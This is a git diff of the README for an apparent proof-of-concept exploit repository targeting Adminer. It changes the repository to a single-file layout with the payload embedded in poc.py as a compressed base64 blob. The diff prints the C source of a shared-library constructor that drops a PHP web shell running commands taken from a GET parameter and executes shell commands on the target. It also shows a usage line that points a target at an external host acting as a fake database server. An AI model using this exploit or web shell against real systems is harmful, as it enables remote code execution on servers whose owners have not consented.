@@ -164,12 +164,12 @@ Attacker                                              Adminer
 ```text
 .
 ├── README.md      # This document
-├── poc.py         # Standalone single-target PoC
-├── payload.c      # Shared library source (constructor payload)
-├── lib.so         # Prebuilt payload (Linux x86_64)
-├── Makefile       # Build lib.so
-└── LICENSE        # MIT
+├── poc.py         # Standalone single-file PoC (embedded payload)
+├── LICENSE        # MIT
+└── .gitignore
 ```
+
+> The repository is intentionally **single-file**: the payload shared library is embedded in `poc.py` as a zlib-compressed base64 blob. No external `lib.so` or compiler is needed to run the PoC.
 
 ---
 
@@ -196,17 +196,7 @@ Attacker                                              Adminer
 
 ## 🚀 Quick Start
 
-### 1. Build the payload (optional)
-
-A prebuilt Linux x86_64 `lib.so` is included. To rebuild it:
-
-```bash
-make
-# or
-gcc -O2 -fPIC -shared -o lib.so payload.c
-```
-
-### 2. Run the PoC
+### 1. Run the PoC
 
 #### Option A — Built-in fake PostgreSQL server
 
@@ -246,7 +236,7 @@ usage: poc.py [-h] (--server SERVER | --advertise ADVERTISE)
 | `--server HOST:PORT` | External host:port the target connects to (must send `S` first) |
 | `--advertise HOST:PORT` | Start the built-in fake server and give this address to the target |
 | `--listen HOST:PORT` | Listen address for the built-in server (default: `0.0.0.0:5432`) |
-| `--payload PATH` | Payload shared library (default: `./lib.so`) |
+| `--payload PATH` | Optional external payload shared library (default: embedded `lib.so`) |
 | `--timeout SECONDS` | HTTP timeout (default: `12`) |
 
 ---
@@ -281,24 +271,43 @@ uid=100(adminer) gid=101(adminer) groups=101(adminer)
 
 ## 🧬 Payload
 
-Source: [`payload.c`](payload.c) · Prebuilt: [`lib.so`](lib.so)
+The payload is a small Linux x86_64 shared library embedded directly in [`poc.py`](poc.py) as a zlib-compressed base64 blob (`LIB_B64`). It is decompressed at runtime and sent as the HTTP POST body, so no separate `lib.so` file is required.
+
+Equivalent C source:
+
+```c
+#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+
+__attribute__((constructor))
+static void adminer_poc_ctor(void) {
+    FILE *f = fopen("adminer_poc.php", "w");
+    if (f) {
+        fputs("<?php echo \"ADMINER_POC_OK\\n\"; "
+              "if (isset($_GET['c'])) { passthru($_GET['c']); } ?>", f);
+        fclose(f);
+    }
+
+    system("id > adminer_poc_id.txt 2>/dev/null; "
+           "pwd > adminer_poc_pwd.txt 2>/dev/null");
+    sleep(1);
+}
+
+const char adminer_poc_pad[65536] = {1};
+```
 
 The constructor:
 
-1. Writes `adminer_poc.php` into the current working directory:
-
-   ```php
-   <?php echo "ADMINER_POC_OK\n"; if (isset($_GET['c'])) { passthru($_GET['c']); } ?>
-   ```
-
+1. Writes `adminer_poc.php` into the current working directory.
 2. Writes `id` and `pwd` output to `adminer_poc_id.txt` and `adminer_poc_pwd.txt`.
 3. Calls `sleep(1)` so the exploit can also be detected via response time.
 4. Includes 64 KB of padding so the request body exceeds PHP's 16 KB temp-file threshold.
 
-Build:
+To use a custom shared library instead of the embedded one:
 
 ```bash
-gcc -O2 -fPIC -shared -o lib.so payload.c
+python3 poc.py https://target.example/adminer.php --server gitee.com:2222 --payload ./custom.so
 ```
 
 ---
